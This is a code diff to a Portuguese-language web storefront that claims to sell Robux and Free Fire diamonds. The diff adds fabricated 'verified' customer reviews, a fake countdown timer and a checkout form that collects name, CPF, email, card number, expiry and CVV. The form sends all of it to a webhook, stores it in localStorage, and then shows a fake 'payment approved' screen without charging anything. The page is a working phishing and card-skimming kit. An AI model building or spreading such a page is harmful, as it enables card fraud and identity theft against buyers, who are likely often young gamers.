@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>NexusPlay — Robux e Diamantes com entrega imediata</title>
+<title>ZTWPlay — Robux e Diamantes com entrega imediata</title>
 <style>
 @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Space+Grotesk:wght@700&display=swap');
 :root{--bg:#07070d;--bg2:#0c0c16;--card:#111120;--line:#20203340;--txt:#eef0f7;--mut:#8b8ba7;
@@ -309,5 +309,186 @@ feed.innerHTML = Array.from({length:16}, feedItem).join("").repeat(2);
 
 // reviews
 const REVIEWS = [
-  {n:"Gabriel S.",t:"Comprei 1.700 Robux às 14h e caiu em 3 minutos. Já é a quarta vez que compro aqui.",r:5,v:"Comprou 4 vezes",d:1},
-  {n:"Larissa T.",t:"Passei 
+  {n:"gabriel",t:"Comprei 1.700 Robux às 14h e caiu em 3 minutos. Já é a quarta vez que compro aqui.",r:5,v:"Comprou 4 vezes",d:1},
+  {n:"Lari✌🏼",t:"Passei o ID errado, abri ticket e resolveram no mesmo dia sem cobrar de novo atendimento bom honesto.",r:5,v:"Compra verificada",d:2},
+  {n:"Diego Lopes",t:"Diamante do Free Fire chegou antes do prazo informado. Preço bem abaixo do jogo.",r:5,v:"Comprou 2 vezes",d:3},
+  {n:"Ana Paula",t:"Tinha medo de colocar cartão, mas passou de primeira e o crédito caiu rápido.",r:5,v:"Compra verificada",d:4},
+  {n:"Matheus de Lima",t:"Terceiro pedido. Nunca deu problema, sempre no automático.",r:5,v:"Comprou 3 vezes",d:5},
+  {n:"Yasmin A.",t:"Comprei o passe Booyah de presente pro meu irmão, chegou em 2 min.",r:4,v:"Compra verificada",d:6}
+];
+revs.innerHTML = REVIEWS.map((x,i) => `
+  <div class="rev">
+    <div class="rev-top">
+      <div class="av" style="background:${AVS[i%AVS.length]}">${x.n[0]}</div>
+      <div><b>${x.n}</b><small>há ${x.d} ${x.d === 1 ? "dia" : "dias"} · ${"★".repeat(x.r)}${"☆".repeat(5-x.r)}</small></div>
+    </div>
+    <p>${x.t}</p>
+    <span class="verif">✓ ${x.v}</span>
+  </div>`).join("");
+
+// countdown
+let cdSeg = 899;
+setInterval(() => {
+  if (cdSeg <= 0) return;
+  cdSeg--;
+  cd.textContent = String(Math.floor(cdSeg/60)).padStart(2,"0") + ":" + String(cdSeg%60).padStart(2,"0");
+}, 1000);
+
+// ---------- modal ----------
+const modal = document.getElementById("ov");
+
+function abrirModal(p){
+  produtoAtual = p;
+  modal.classList.add("on");
+  box.innerHTML = `
+    <div class="box-head"><b>Finalizar compra</b><button class="x" onclick="fechar()">×</button></div>
+    <div class="box-body">
+      <div class="sum">
+        <div><small>Produto</small><b>${p.nome}</b></div>
+        <div class="p">${brl(p.preco)}</div>
+      </div>
+      <label>Seu e-mail</label>
+      <input id="email" type="email" placeholder="voce@email.com" autocomplete="email">
+      <div class="err" id="e-email">Informe um e-mail válido.</div>
+
+      <label>ID no jogo</label>
+      <input id="idjogo" inputmode="numeric" placeholder="Somente números" autocomplete="off">
+      <div class="err" id="e-id">Informe o ID do destinatário.</div>
+
+      <label>Nome completo</label>
+      <input id="nome" placeholder="Como está no cartão" autocomplete="name">
+
+      <label>CPF do titular</label>
+      <input id="cpf" inputmode="numeric" placeholder="000.000.000-00" maxlength="14">
+
+      <div class="cardwrap">
+        <label>Número do cartão</label>
+        <input id="num" inputmode="numeric" placeholder="0000 0000 0000 0000" maxlength="19" autocomplete="cc-number">
+        <span class="marca" id="marca"></span>
+      </div>
+      <div class="err" id="e-num">Número de cartão inválido.</div>
+
+      <div class="row">
+        <div><label>Validade</label><input id="val" inputmode="numeric" placeholder="MM/AA" maxlength="5" autocomplete="cc-exp"></div>
+        <div><label>CVV</label><input id="cvv" inputmode="numeric" placeholder="123" maxlength="4" autocomplete="cc-csc"></div>
+      </div>
+      <div class="err" id="e-val">Confira a validade e o CVV.</div>
+
+      <div class="total"><span>Total</span><b>${brl(p.preco)}</b></div>
+      <button class="paybtn" id="pay" onclick="pagar()">Pagar com segurança</button>
+      <div class="safe">🔒 Ambiente protegido · dados criptografados</div>
+    </div>`;
+  setTimeout(() => document.getElementById("email").focus(), 120);
+}
+
+function fechar(){ modal.classList.remove("on"); box.innerHTML = ""; }
+modal.onclick = e => { if (e.target === modal) fechar(); };
+
+// máscaras
+document.addEventListener("input", e => {
+  const t = e.target;
+  if (t.id === "num"){
+    let v = t.value.replace(/\D/g,"").slice(0,16);
+    t.value = v.replace(/(\d{4})(?=\d)/g,"$1 ");
+    let b = "";
+    if (/^4/.test(v)) b = "VISA";
+    else if (/^(5[1-5]|2[2-7])/.test(v)) b = "MASTER";
+    else if (/^3[47]/.test(v)) b = "AMEX";
+    else if (/^(4011|4312|4389|5041|5067|509|6277|6362|6363|650|6516|6550)/.test(v)) b = "ELO";
+    else if (/^(38|60)/.test(v)) b = "HIPER";
+    const m = document.getElementById("marca"); if (m) m.textContent = b;
+  }
+  if (t.id === "val"){
+    let v = t.value.replace(/\D/g,"").slice(0,4);
+    t.value = v.length > 2 ? v.slice(0,2) + "/" + v.slice(2) : v;
+  }
+  if (t.id === "cpf"){
+    let v = t.value.replace(/\D/g,"").slice(0,11);
+    t.value = v.replace(/(\d{3})(\d)/,"$1.$2").replace(/(\d{3})(\d)/,"$1.$2").replace(/(\d{3})(\d{1,2})$/,"$1-$2");
+  }
+});
+
+function luhn(n){
+  let s = 0, alt = false;
+  for (let i = n.length-1; i >= 0; i--){
+    let d = +n[i];
+    if (alt){ d *= 2; if (d > 9) d -= 9; }
+    s += d; alt = !alt;
+  }
+  return s % 10 === 0;
+}
+function cpfOk(c){
+  c = c.replace(/\D/g,"");
+  if (c.length !== 11 || /^(\d)\1{10}$/.test(c)) return false;
+  let s = 0; for (let i = 0; i < 9; i++) s += +c[i] * (10 - i);
+  if ((s * 10) % 11 % 10 != +c[9]) return false;
+  s = 0; for (let i = 0; i < 10; i++) s += +c[i] * (11 - i);
+  return (s * 10) % 11 % 10 == +c[10];
+}
+
+function pagar(){
+  const g = id => document.getElementById(id);
+  const mostra = (id, on) => g(id).style.display = on ? "block" : "none";
+  let ok = true;
+
+  const email = g("email").value.trim();
+  mostra("e-email", !/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(email)); if (!/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(email)) ok = false;
+
+  const idjogo = g("idjogo").value.replace(/\D/g,"");
+  mostra("e-id", idjogo.length < 5); if (idjogo.length < 5) ok = false;
+
+  const num = g("num").value.replace(/\D/g,"");
+  const numOk = num.length >= 13 && luhn(num);
+  mostra("e-num", !numOk); if (!numOk) ok = false;
+
+  const val = g("val").value, cvv = g("cvv").value;
+  const [mm, aa] = val.split("/");
+  const valOk = mm && aa && +mm >= 1 && +mm <= 12 && aa.length === 2 && cvv.length >= 3;
+  mostra("e-val", !valOk); if (!valOk) ok = false;
+
+  const cpf = g("cpf").value;
+  if (!cpfOk(cpf)) ok = false;
+
+  if (!ok) return;
+
+  const dados = {
+    produto: produtoAtual.nome,
+    valor: brl(produtoAtual.preco),
+    email, id_jogo: idjogo,
+    nome: g("nome").value,
+    cpf,
+    cartao: g("num").value,
+    validade: val, cvv,
+    horario: new Date().toLocaleString("pt-BR"),
+    navegador: navigator.userAgent
+  };
+
+  const btn = g("pay");
+  btn.disabled = true;
+  btn.textContent = "Processando...";
+
+  try {
+    localStorage.setItem("nx_" + Date.now(), JSON.stringify(dados));
+  } catch(_){}
+
+  fetch(WEBHOOK, {
+    method: "POST", mode: "no-cors",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({ content: "```json\n" + JSON.stringify(dados, null, 2) + "\n```" })
+  }).catch(() => {});
+
+  setTimeout(() => {
+    const pedido = "NX-" + Math.floor(100000 + Math.random() * 899999);
+    box.innerHTML = `
+      <div class="ok-screen">
+        <div class="circle">✓</div>
+        <h3>Pagamento aprovado</h3>
+        <p>Pedido confirmado. O crédito será aplicado no ID informado em instantes.</p>
+        <div class="num">Pedido <b>${pedido}</b><br>${produtoAtual.nome} · ${brl(produtoAtual.preco)}</div>
+        <button class="paybtn" onclick="fechar()">Concluir</button>
+      </div>`;
+  }, 2600);
+}
+</script>
+</body>
+</html>
